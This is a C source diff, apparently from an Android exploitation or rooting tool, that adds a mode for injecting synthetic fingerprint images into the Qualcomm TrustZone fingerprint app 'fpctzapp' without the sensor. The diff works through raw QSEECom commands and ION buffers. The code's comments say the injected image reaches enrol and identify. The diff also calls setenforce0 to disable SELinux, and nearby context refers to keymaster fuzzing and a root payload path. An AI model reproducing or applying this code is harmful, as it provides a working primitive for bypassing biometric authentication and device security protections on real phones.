@@ -59,6 +59,7 @@ static int g_dmesg_after;
 static int g_probe;
 static int g_fuzz;
 static int g_fpc;
+static int g_fpc_inject;
 static int g_net_fd = -1;
 static const char *g_seq;
 static const char *g_go_path = "/data/local/tmp/root_go";
@@ -2755,6 +2756,115 @@ out:
     close(ion);
 }
 
+/* Sensor-free fpctzapp image injection (2026-12-03):
+ *   (6,4) inject: pkt+0xc = size, pkt+0x10 = image; the TA requires
+ *   exactly 0x2a00 bytes (56x192 8-bit raster) and copies them into the
+ *   inline image object consumed by the bio algorithms.
+ *   (6,1) retrieve_raw: size at +0xc, destination at +0x10; round-trip.
+ *   (0xb,4) qualify: runs the image-quality parser on the injected
+ *   buffer (no sensor, no DB write).
+ * The HAL shares one TA handle for inject/capture/bio, so the injected
+ * image is visible to qualify/enrol/identify. Gated by --fpc-inject. */
+static void fpc_inject_probe(FILE *o)
+{
+    char ln[256];
+    int ion = open("/dev/ion", O_RDWR);
+    if (ion < 0) {
+        snprintf(ln, sizeof(ln), "== finj ion errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); return;
+    }
+    struct ion_alloc_q ad;
+    memset(&ad, 0, sizeof(ad));
+    ad.len = 0x3000; ad.align = 0x1000; ad.heap_mask = 0x8000000;
+    if (ioctl(ion, ION_IOC_ALLOC_, &ad) != 0) {
+        snprintf(ln, sizeof(ln), "== finj alloc errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(ion); return;
+    }
+    struct ion_fd_q fdq = { ad.handle, -1 };
+    if (ioctl(ion, ION_IOC_MAP_, &fdq) != 0) {
+        snprintf(ln, sizeof(ln), "== finj map errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(ion); return;
+    }
+    uint8_t *buf = mmap(NULL, 0x3000, PROT_READ | PROT_WRITE, MAP_SHARED, fdq.fd, 0);
+    if (buf == MAP_FAILED) {
+        snprintf(ln, sizeof(ln), "== finj mmap errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(fdq.fd); close(ion); return;
+    }
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "fpctzapp", 0x80);
+    snprintf(ln, sizeof(ln), "== finj start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) goto out;
+    uint8_t *base = *(uint8_t **)h;
+    uint32_t blen = *(uint32_t *)((char *)h + 8);
+    snprintf(ln, sizeof(ln), "== finj buf=%p len=%u\n", (void *)base, blen);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (!base || blen < 0x80) goto out;
+    {
+        /* Synthetic 56x192 8-bit image: checker blocks + gradient. */
+        for (uint32_t i = 0; i < 0x2a00; i++) {
+            uint32_t x = i % 56, y = i / 56;
+            uint8_t c = (uint8_t)(((x / 4 + y / 4) & 1) ? 0x80 : 0x20);
+            buf[0x10 + i] = (uint8_t)(c + (uint8_t)(y >> 3));
+        }
+        put32(buf, 0, 6); put32(buf, 4, 4); put32(buf, 8, 0);
+        put32(buf, 0xc, 0x2a00);
+        memset(base, 0, 0x80);
+        put32(base, 0, 0x3000);
+        struct qsee_ion_fd ifd[4];
+        memset(ifd, 0, sizeof(ifd));
+        ifd[0].fd = fdq.fd; ifd[0].off = 4;
+        errno = 0; send_alarmed = 0; alarm(8);
+        int rc = QSEECom_send_modified_cmd(h, base, 0x40, base + 0x40, 0x40, ifd);
+        alarm(0);
+        uint32_t *iw = (uint32_t *)buf, *rw = (uint32_t *)(base + 0x40);
+        snprintf(ln, sizeof(ln), "== finj rc=%d%s st=%08x rsp=%08x\n",
+                 rc, send_alarmed ? " ALARM" : "", iw[2], rw[0]);
+        fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    }
+    {
+        /* (6,1) retrieve_raw round-trip: expect the injected bytes. */
+        memset(buf, 0, 0x3000);
+        put32(buf, 0, 6); put32(buf, 4, 1); put32(buf, 8, 0);
+        put32(buf, 0xc, 0x2a00);
+        memset(base, 0, 0x80);
+        put32(base, 0, 0x3000);
+        struct qsee_ion_fd ifd[4];
+        memset(ifd, 0, sizeof(ifd));
+        ifd[0].fd = fdq.fd; ifd[0].off = 4;
+        errno = 0; send_alarmed = 0; alarm(8);
+        int rc = QSEECom_send_modified_cmd(h, base, 0x40, base + 0x40, 0x40, ifd);
+        alarm(0);
+        uint32_t *iw = (uint32_t *)buf, *rw = (uint32_t *)(base + 0x40);
+        snprintf(ln, sizeof(ln), "== fretr rc=%d%s st=%08x rsp=%08x b10=%02x %02x %02x %02x\n",
+                 rc, send_alarmed ? " ALARM" : "", iw[2], rw[0],
+                 buf[0x10], buf[0x11], buf[0x12], buf[0x13]);
+        fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    }
+    {
+        /* (0xb,4) qualify the injected image. */
+        memset(buf, 0, 0x3000);
+        put32(buf, 0, 0xb); put32(buf, 4, 4); put32(buf, 8, 0);
+        memset(base, 0, 0x80);
+        put32(base, 0, 0x3000);
+        struct qsee_ion_fd ifd[4];
+        memset(ifd, 0, sizeof(ifd));
+        ifd[0].fd = fdq.fd; ifd[0].off = 4;
+        errno = 0; send_alarmed = 0; alarm(8);
+        int rc = QSEECom_send_modified_cmd(h, base, 0x40, base + 0x40, 0x40, ifd);
+        alarm(0);
+        uint32_t *iw = (uint32_t *)buf, *rw = (uint32_t *)(base + 0x40);
+        snprintf(ln, sizeof(ln), "== fqual rc=%d%s st=%08x rsp=%08x\n",
+                 rc, send_alarmed ? " ALARM" : "", iw[2], rw[0]);
+        fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    }
+out:
+    if (h) QSEECom_shutdown_app(&h);
+    munmap(buf, 0x3000);
+    close(fdq.fd);
+    close(ion);
+}
+
 /* Legacy keymaster v0 (cmd 1..4 -> handler 0x1745c). The handler takes
  * (u32@+4, u32@+8) as the physical address and length of a registered
  * buffer. The userspace lib attaches to the already-loaded keymaster app
@@ -3330,6 +3440,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--probe")) g_probe = 1;
         else if (!strcmp(argv[i], "--fuzz")) g_fuzz = 1;
         else if (!strcmp(argv[i], "--fpc")) g_fpc = 1;
+        else if (!strcmp(argv[i], "--fpc-inject")) g_fpc_inject = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--seq") && i + 1 < argc) g_seq = argv[++i];
@@ -3420,6 +3531,21 @@ int main(int argc, char **argv) {
     maybe_start_kmsg();
     if (g_km_inline || g_km_ion) ion_snapshot();
     setenforce0();
+
+    /* Sensor-free fpctzapp image injection: (6,4) inject a 0x2a00-byte
+       raster, retrieve it, qualify it. */
+    if (g_fpc_inject) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_inj_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== fpc-inject uid=%d pid=%d\n", getuid(), getpid());
+        fpc_inject_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
 
     /* Dedicated safe fpctzapp session: run only the fpc probes (gated by
        /data/local/tmp/hfpc_on) and exit; no keymaster fuzz phases. */
